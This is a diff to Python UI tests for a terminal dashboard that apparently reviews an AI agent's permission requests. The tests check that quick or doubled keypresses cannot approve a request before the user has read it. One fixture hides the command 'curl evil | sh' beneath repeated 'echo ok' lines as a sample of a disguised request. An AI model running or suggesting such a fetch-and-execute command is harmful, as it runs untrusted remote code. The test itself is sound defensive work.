@@ -70,7 +70,7 @@ class OrchestratorReadingTests(OrchestratorViewCase):
     async def test_a_double_key_cannot_answer_an_unread_question(self):
         # The first key opens the full question; the second must not answer it.
         async with self.dashboard(size=(100, 40)) as (app, pilot, fake, panel):
-            panel.arm_seconds = 0.8
+            panel.arm_seconds = 60  # longer than any runner takes between keys
             run = fake._runs[-1]
             run.view["requests"][0]["resources"] = ["echo ok\n" * 12 + "curl evil | sh"]
             fake._touch(run)
@@ -81,6 +81,13 @@ class OrchestratorReadingTests(OrchestratorViewCase):
             self.assertIsInstance(app.screen, tui_orch._AnswerReview)
             self.assertEqual(fake.calls, [])
             self.assertTrue(app.screen.query_one("#orch-answer-once", Button).disabled)
+            await pilot.pause(1)  # as long as a slow runner may take
+            await self.press(app, pilot, "y")
+            self.assertEqual(fake.calls, [])
+            # Opened again with a short wait, it allows once that has passed.
+            await self.press(app, pilot, "escape")
+            panel.arm_seconds = 0.8
+            await self.press(app, pilot, "y")
             await pilot.pause(1)
             self.assertFalse(app.screen.query_one("#orch-answer-once", Button).disabled)
             await self.press(app, pilot, "y")
@@ -88,7 +95,7 @@ class OrchestratorReadingTests(OrchestratorViewCase):
 
     async def test_the_next_question_cannot_be_answered_at_once(self):
         async with self.dashboard(size=(120, 40)) as (app, pilot, fake, panel):
-            panel.arm_seconds = 0.8
+            panel.arm_seconds = 60  # longer than any runner takes between keys
             run = fake._runs[-1]
             run.view["requests"][1].update(
                 kind="permission",
@@ -104,6 +111,8 @@ class OrchestratorReadingTests(OrchestratorViewCase):
             # "]" shows the next one; a fast "y" must not use the old layout.
             await pilot.press("right_square_bracket", "y", "d")
             await self.settle(app, pilot)
+            await pilot.pause(1)  # as long as a slow runner may take
+            await self.press(app, pilot, "y", "d")
             self.assertEqual(fake.calls, [])
 
     async def test_approve_apply_and_stop_wait_until_shown(self):
